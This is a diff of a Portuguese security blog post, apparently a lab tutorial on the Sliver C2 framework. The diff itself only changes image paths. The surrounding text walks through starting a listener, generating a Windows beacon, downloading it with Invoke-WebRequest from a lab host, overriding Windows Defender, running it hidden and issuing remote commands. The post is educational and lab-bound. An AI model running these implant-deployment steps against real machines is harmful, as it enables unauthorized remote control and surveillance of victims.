@@ -3,7 +3,7 @@ title: "C2 na prática: como hackers controlam centenas de máquinas de uma vez 
 description: "Como frameworks de C2, como o Sliver, controlam centenas de máquinas comprometidas com beacons e listeners. Laboratório prático com Kali e Windows."
 date: 2026-12-29T00:36:16-03:00
 slug: "c2-na-pratica-laboratorio-com-sliver"
-image: "c2-capa.png"
+image: "/p/c2-na-pratica-laboratorio-com-sliver/c2-capa.png"
 categories:
     - "Segurança"
 tags:
@@ -38,7 +38,7 @@ Existem dezenas de frameworks de C2, mas o mercado criminoso se consolidou em to
 
 Para este artigo escolhi o Sliver por ser um framework open source bem completo e que é utilizado em ataques reais.
 
-![Página do site do framework Sliver](sliver-site.png)\
+![Página do site do framework Sliver](/p/c2-na-pratica-laboratorio-com-sliver/sliver-site.png)\
 *Site do framework Sliver*
 
 ### Beacon vs. sessão interativa
@@ -54,7 +54,7 @@ O modo beacon é o preferido em operações reais porque gera muito menos tráfe
 
 Ataques a alvos específicos normalmente envolvem apenas uma ou algumas máquinas comprometidas. Mas quando o objetivo é atingir um grande número de vítimas, a operação precisa ser escalável.
 
-![Diagrama de exemplo de uma botnet](diagrama-botnet.png)\
+![Diagrama de exemplo de uma botnet](/p/c2-na-pratica-laboratorio-com-sliver/diagrama-botnet.png)\
 *Diagrama de exemplo de uma botnet*
 
 Pensando nas famosas botnets, onde centenas ou milhares de máquinas são controladas remotamente, o atacante precisa de uma infraestrutura que suporte esse volume e que seja difícil de derrubar.
@@ -72,7 +72,7 @@ Como o objetivo é atingir o maior número de máquinas possível, o atacante pr
 - **Comprometimento de cadeia de suprimentos (supply chain):** quando o atacante compromete um software ou atualização legítima, distribuindo o implant para todo mundo que confia naquele fornecedor.
 - **Exploração direta:** quando o atacante já tem acesso a uma máquina (por uma vulnerabilidade, por exemplo) e usa esse acesso para espalhar o implant lateralmente para outras máquinas da mesma rede.
 
-![Animação ilustrando a distribuição do implant](distribuicao-implant.gif)
+![Animação ilustrando a distribuição do implant](/p/c2-na-pratica-laboratorio-com-sliver/distribuicao-implant.gif)
 
 Em qualquer um desses casos, o resultado é o mesmo: um número grande de máquinas diferentes, com o mesmo implant instalado, todas configuradas para falar com o mesmo (ou os mesmos) servidor de C2.
 
@@ -89,7 +89,7 @@ Para isso, é comum usar:
 
 A arquitetura comum é essa: vetores de distribuição em massa e uma infraestrutura resiliente, muitas vezes hospedada em **bulletproof hosting** (provedores que ignoram abusos e reclamações, permitindo que criminosos mantenham o C2 no ar sem risco de derrubada por pedidos legais).
 
-![Gato se escondendo](gato-escondendo.gif)\
+![Gato se escondendo](/p/c2-na-pratica-laboratorio-com-sliver/gato-escondendo.gif)\
 *Gato se escondendo*
 
 ## Na prática: montando um servidor C2 e atacando um alvo
@@ -105,7 +105,7 @@ Para esse laboratório, usei o meu servidor Proxmox para criar duas máquinas vi
 
 Diferente das operações reais, aqui é tudo bem simples: ambas as máquinas na mesma rede, sem redirectors, sem antivírus, sem firewall e sem nenhuma camada de evasão. O objetivo é ver o mecanismo cru, sem ruído.
 
-![As duas VMs no Proxmox](proxmox-vms.png)\
+![As duas VMs no Proxmox](/p/c2-na-pratica-laboratorio-com-sliver/proxmox-vms.png)\
 **As duas VMs no Proxmox: 100 (Windows vítima), 101 (Kali, servidor/operador)**
 
 ### 1. Instalando o Sliver no Kali
@@ -130,7 +130,7 @@ sliver
 
 No primeiro boot ele gera as chaves do servidor e abre o console interativo. A partir daí todos os comandos são digitados dentro do prompt *sliver >*.
 
-![Console do Sliver no Kali](sliver-console.png)
+![Console do Sliver no Kali](/p/c2-na-pratica-laboratorio-com-sliver/sliver-console.png)
 
 ### 2. Configurando o listener
 
@@ -146,7 +146,7 @@ O *0.0.0.0* faz o listener aceitar conexões em qualquer interface da VM Kali, e
 sliver > jobs
 ```
 
-![Listener mTLS rodando como job](listener-mtls-jobs.png)\
+![Listener mTLS rodando como job](/p/c2-na-pratica-laboratorio-com-sliver/listener-mtls-jobs.png)\
 *job rodando*
 
 ### 3. Gerando o implant (beacon) para Windows
@@ -179,10 +179,10 @@ A geração não é instantânea: o Sliver compila o Go e ofusca os símbolos, o
 file /home/kali/implants/lab-beacon.exe
 ```
 
-![Beacon gerado pelo Sliver](beacon-gerado.png)\
+![Beacon gerado pelo Sliver](/p/c2-na-pratica-laboratorio-com-sliver/beacon-gerado.png)\
 *Beacon gerado*
 
-![Arquivo .exe compilado PE32+](arquivo-pe32-exe.png)\
+![Arquivo .exe compilado PE32+](/p/c2-na-pratica-laboratorio-com-sliver/arquivo-pe32-exe.png)\
 *Arquivo .exe compilado PE32+*
 
 ### 4. Implantando no Windows
@@ -196,7 +196,7 @@ cd /home/kali/implants/
 python3 -m http.server 8000
 ```
 
-![Servidor HTTP no Kali e Windows recém-instalado](servidor-http-kali.png)\
+![Servidor HTTP no Kali e Windows recém-instalado](/p/c2-na-pratica-laboratorio-com-sliver/servidor-http-kali.png)\
 *Na esquerda, o Kali hospedando o malware; na direita, o Windows recém-instalado*
 
 Na VM Windows, pelo PowerShell:
@@ -205,7 +205,7 @@ Na VM Windows, pelo PowerShell:
 Invoke-WebRequest -Uri http://192.168.30.183:8000/lab-beacon.exe -OutFile C:\Users\lab\lab-beacon.exe
 ```
 
-![Download do implant no Windows](download-implant-windows.png)\
+![Download do implant no Windows](/p/c2-na-pratica-laboratorio-com-sliver/download-implant-windows.png)\
 *Baixando o implant*
 
 **O INESPERADO ACONTECEU!**
@@ -213,11 +213,11 @@ Invoke-WebRequest -Uri http://192.168.30.183:8000/lab-beacon.exe -OutFile C:\Use
 
 Brincadeiras à parte, por mais básico que o Windows Defender seja, ele conseguiu detectar que tinha algo suspeito em nosso executável. Como criamos ele “cru”, sem nenhuma evasão, fica fácil para qualquer EDR identificá-lo.
 
-![Windows Defender detectando o implant](defender-deteccao.png)
+![Windows Defender detectando o implant](/p/c2-na-pratica-laboratorio-com-sliver/defender-deteccao.png)
 
 Bom, eu só marquei no Windows Defender que é para ele manter o arquivo. Vamos continuar.
 
-![Permitindo o arquivo no Windows Defender](defender-permitir.gif)\
+![Permitindo o arquivo no Windows Defender](/p/c2-na-pratica-laboratorio-com-sliver/defender-permitir.gif)\
 *Windows Defender depois que eu falei que estava tudo certo*
 
 Depois é só executar. Para não ficar uma janela preta aberta na tela, o implant foi executado como processo em background (é um binário com subsistema GUI, então a janela nem sempre aparece, mas no laboratório deixei explícito):
@@ -228,7 +228,7 @@ Start-Process C:\Users\lab\lab-beacon.exe -WindowStyle Hidden
 
 E pronto. Nosso malware está rodando.
 
-![lab-beacon.exe rodando](implant-rodando.png)\
+![lab-beacon.exe rodando](/p/c2-na-pratica-laboratorio-com-sliver/implant-rodando.png)\
 *lab-beacon.exe rodando*
 
 ### 5. Sessão aberta: operando o beacon
@@ -239,7 +239,7 @@ De volta ao console do Sliver, agora no Kali: o beacon aparece na lista assim qu
 sliver > beacons
 ```
 
-![Beacons ativos no Sliver](beacons-ativos.png)\
+![Beacons ativos no Sliver](/p/c2-na-pratica-laboratorio-com-sliver/beacons-ativos.png)\
 *Beacons ativos, olha nosso alvo aí.*
 
 A coluna **Next Check-in** mostra quando ele vai falar de novo. Diferente de uma sessão, o beacon não é uma conexão persistente: cada comando que você digita entra numa fila e só é entregue quando o implant acorda e pergunta “tem algo pra mim?”.
@@ -265,24 +265,24 @@ Comandos básicos que testei dentro dele:
 [beacon] sliver > screenshot
 ```
 
-![Comandos executados no beacon](comandos-beacon.png)\
+![Comandos executados no beacon](/p/c2-na-pratica-laboratorio-com-sliver/comandos-beacon.png)\
 *Comandos executados.*
 
 Repare numa coisa: os comandos foram transformados em tasks, porque o Sliver está esperando o próximo check-in do beacon.
 
 Em modo sessão interativa o retorno seria imediato. É exatamente esse o custo do “low and slow”: você troca velocidade por discrição, e troca conexão persistente por check-ins espaçados. Numa operação com centenas de máquinas, é um preço que vale a pena.
 
-![Tasks finalizadas](tasks-finalizadas.png)\
+![Tasks finalizadas](/p/c2-na-pratica-laboratorio-com-sliver/tasks-finalizadas.png)\
 *Tasks finalizadas.*
 
-![Screenshot tirado pelo implant](screenshot-implant.png)\
+![Screenshot tirado pelo implant](/p/c2-na-pratica-laboratorio-com-sliver/screenshot-implant.png)\
 *Screenshot que nosso implant tirou.*
 
 ## Conclusão
 
 Com esse laboratório simples, conseguimos ver na prática como funciona um framework de C2 moderno, e como ele permite que um atacante controle centenas de máquinas comprometidas de forma eficiente e discreta.
 
-![Gato](gato.gif)\
+![Gato](/p/c2-na-pratica-laboratorio-com-sliver/gato.gif)\
 *gato*
 
 E por favor: NÃO implante nada em máquina que não seja sua.
